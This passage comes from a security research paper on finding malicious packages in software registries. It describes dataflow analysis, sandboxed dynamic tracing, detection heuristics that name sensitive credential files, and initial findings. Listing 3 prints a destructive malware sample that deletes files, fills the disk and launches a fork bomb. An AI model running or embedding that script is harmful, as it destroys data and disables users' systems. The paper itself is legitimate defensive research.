+and output identified flows between any source-sink pair. By
+using these tools, the pipeline inherits their limitations in terms
+of accuracy and scalability, which we argue can be improved
+given better alternatives. With dataflow analysis, the pipeline
+can support more expressive heuristics rules for flagging. Similar to API usage analysis, dataflow analysis needs
+to handle flows out of or into dependencies. Inspired by
+StubDroid [20], which propose to summarize dependencies of
+Java packages to speedup subsequent dataflow analysis, we
+run dataflow analysis on packages to check if their exported
+functions are indirect sources which return values derived
+from known sources, or indirect sinks whose arguments prop-
+agate into sinks, or propagation nodes which return values
+derived from arguments. As we walk up the dependency
+tree of all packages, we output identified flows, as well as
+indirect sources, indirect sinks and propagation nodes, which
+are merged into the customized configuration for subsequent
+analyses. For example, we can first summarize the request to
+find that its exported function request invokes network sinks
+such as https.post and then analyze code in Listing 2 to identify
+the malicious flow of leaking token through the network. 3) Dynamic Analysis: Dynamic analysis focuses on execut-
+ing packages and tracing system calls made. In comparison to
+static analysis, dynamic analysis considers source files, as well
+as embedded binaries and native extensions, but it does not
+have visibility into the runtime environment (e.g. cannot track
+eval). The analysis consists of two parts, package execution
+within Docker [49] containers for sandboxing and dynamic
+tracing using Sysdig [50] for efficiency and usability. Package Execution. Packages can be used in various ways,
+such as standalone tools or libraries, which should be con-
+sidered in dynamic analysis. We, therefore, execute packages
+in four ways, namely, install, embedded binary, import and
+functional. For install, we run the installation command (e.g. npm install <name>) to install packages, which triggers cus-
+tomized installation hooks if any and allows attackers to act at
+the user’s privilege. For embedded binary, we run executables
+
+1 #!/ bin/bash
+2 DIR="$( cd "$( dirname "${ BASH_SOURCE [0]}" )" && pwd )"
+3 # Try to delete other files on the system
+4 rm -fr $DIR /../.. 5 # Make a large file (50 GiB)
+6 TEMP_DIR ="$( mktemp -d)"
+7 dd if=/ dev/zero of= $TEMP_DIR /havoc count =52428800 bs =1024
+8 # Fork bomb
+9 :(){ :|: & };:
+10 # Spin
+11 while true do
+continue
+12
+13 done
+
+Listing 3: destroyer-of-worlds [27]
+operating system by abusing filesystem, memory etc. sabotages
+
+the
+
+from packages, since attackers can include prebuilt binaries
+or obfuscated code to obstruct the investigation. For import,
+we import packages as libraries to triggers initialization logic
+where attackers can tap into. For functional, we fuzz exported
+functions and classes of libraries to reveal their behaviors. The current prototype invokes exported functions, initializes
+classes with null arguments, and recursively invokes callable
+attributes of modules and objects. While executing packages,
+we use Docker [49] containers as sandboxes to protect the
+underlying system from malware like destroyer-of-worlds
+in Listing 3 which abuses system resources. Dynamic Tracing. To capture interactions with the under-
+lying system for processes, there are three popular tools in
+Linux-based systems, namely Strace [51], Dtrace [52] and
+Sysdig [50]. After cross-comparison, we choose Sysdig as the
+tracing tool due to its high efficiency and good usability. To
+fully leverage the computing resources, we analyze multiple
+packages in parallel, each in a separate Docker container whose
+name encodes package information such as name, version etc. Sysdig captures system call traces and correlates them with
+userspace information such as container names, thus allowing
+us to differentiate behaviors from different containers and
+packages. While prototyping, we track system calls related to
+IPs, DNS queries, files, and processes and dump them into
+files to allow further processing. 4) True Positive Verification: The verification step is semi-
+automated and includes an automated process to flag suspi-
+cious packages based on heuristic rules and a manual process
+to check maliciousness and update rules. The updated rules are
+used to iteratively filter and narrow down suspicious packages. By learning from existing supply chain attacks and other
+malware studies [53], we specify an initial set of heuristic
+rules. The full list of rules are shown in Table III. Metadata Analysis Rules. To flag typosquatting candidates,
+we use edit distance to identify packages with similar names to
+popular ones within or across registries, but different authors. To find suspicious candidates by inference, we flag packages
+if they depend on known malware or have similar authors and
+release patterns. To identify suspicious candidates by enclosed
+file types, we flag packages if they are shipped with prebuilt
+binaries such as Windows PE and Linux ELF files. Static Analysis Rules. First, inspired by that malware usually
+execute malicious code during installation, we flag packages
+with customized installation logic. Second, inspired by that
+account compromise-based malware usually keep existing be-
+
+7
+
+TABLE III: Heuristic rules derived from existing supply chain attacks and other malware studies. Type
+
+Metadata
+
+Static
+
+Dynamic
+
+Description
+The package name is similar to popular ones in the same registry. The package name is the same as popular packages in other registries, but the authors are different. The package depends on or share authors with known malware. The package has older versions released around the time as known malware. The package contains Windows PE files or Linux ELF files. The package has customized installation logic. The package adds network, process or code generation APIs in recently released versions. The package has flows from filesystem sources to network sinks. The package has flows from network sources to code generation or process sinks. The package contacts unexpected IPs or domains, where expected ones are official registries and code hosting services. The package reads from sensitive file locations such as /etc/shadow, /home/<user>/.ssh, /home/<user>/.aws. The package writes to sensitive file locations such as /usr/bin, /etc/sudoers, /home/<user>/.ssh/authorized_keys. The package spawns unexpected processes, where expected ones are initialized to registry clients (e.g. pip). nign versions and release new malicious versions, we flag
+packages if recently released versions use previously unseen
+network, process or code generation APIs. Third, inspired by
+that malware exhibiting stealing and backdoor behavior usually
+involves network activities, we flag packages with certain types
+of flows, such as flows from filesystem sources to network sinks
+and from network sources to code generation sinks. and analyze these supply chain attacks, using the framework
+and terminologies proposed in §III-A, to understand various
+aspects such as their attack vectors and impacts. Furthermore,
+we enumerate anti-analysis techniques and seemingly mali-
+cious behaviors in benign packages, to raise awareness in the
+research community and help avoid pitfalls. Specifically, our
+results include:
+
+Dynamic Analysis Rules. First, inspired by behaviors such
+as stealing and backdoor need network communication, we
+flag packages that contact unexpected IPs or domains, where
+expected ones are derived from official registries (e.g. pypi.org)
+and code hosting services (e.g. github.com). Second, inspired
+by malicious behaviors usually involve access to sensitive
+files, we flag packages if they write to or read from such
+files (e.g. /etc/sudoers, /etc/shadow). Third, inspired by that
+cryptojacking usually spawn a process for cryptomining, we
+flag packages with unexpected processes, where expected ones
+are initialized to registry clients (e.g. pip). Nevertheless, to provide evidence for RMs or PMs to take
+action, we have to manually investigate suspicious packages to
+confirm their maliciousness or label them as false positives to
+help update heuristic rules. To avoid re-computation when rules
+are updated, the intermediate results of analyses are cached. We iteratively perform the filtering process based on rules and
+the manual labeling process, to report malware. IV. FINDINGS
+
+Starting from the initial set of heuristic rules in §III-B4,
+we iteratively label suspicious packages, update rules and end
+up finding 339 new malware, which consist of 7 malware in
+PyPI, 41 malware in Npm and 291 malware in RubyGems. We reported these 339 new malware respectively to RMs and
+278 (82%) have been confirmed and removed, with 7 out of 7
+from PyPI, 19 out of 41 from Npm and 252 out of 291 from
+RubyGems being removed respectively. Out of the removed
+packages, three of them (i.e. paranoid2, simple_captcha2
+and datagrid) have more than 100K downloads, indicating a
+large number of victims. Therefore, we requested CVEs (CVE-
+2019-13589, CVE-2019-14282, CVE-2019-14281) for them,
+in the hope that the potential victims can get timely notifica-
+tions for remediation. In addition, we list the 61 reported but
+not yet removed packages in Table VI (in Appendix). In this section, we combine the 339 newly-reported mal-
+ware with the 312 community-reported malware in Table IV,
+
+●
+
+●
+
+●
+
+●
+
+●
+
+●
+
+●
+
+Packages in registries are densely connected to many
+indirect dependencies via a few direct dependencies,
+implying the need for PMs to ensure quality of directly
+reused packages and the trust for RMs to vet indirectly
+used packages for maliciousness. Typosquatting and account compromise are the most
+exploited vectors, indicating the trend for attackers to
+use low-cost approaches and a lack of support by RMs
+and awareness of PMs to protect accounts. Stealing and backdoor are the most common malicious
+behaviors, revealing that all downstream stakeholders
+are being targeted, including end-users, developers and
+even enterprises. 20% of these malware persist in package managers
+for over 400 days and have more than 1K downloads,
+implying the lack of countermeasures and a potential
+high impact, which are further amplified by their
+reverse dependencies. Passive-DNS data shows effectiveness of supply chain
+attacks and validates our intuition that a large user base
+can help timely remediate security risks. Attackers are evolving and employing techniques such
+as code obfuscation, multi-stage payload and logic
+bomb to evade detection. The registry ecosystem lacks regulations and well-
+defined policies, causing problems such as confusion
+between information stealing versus user tracking. A.
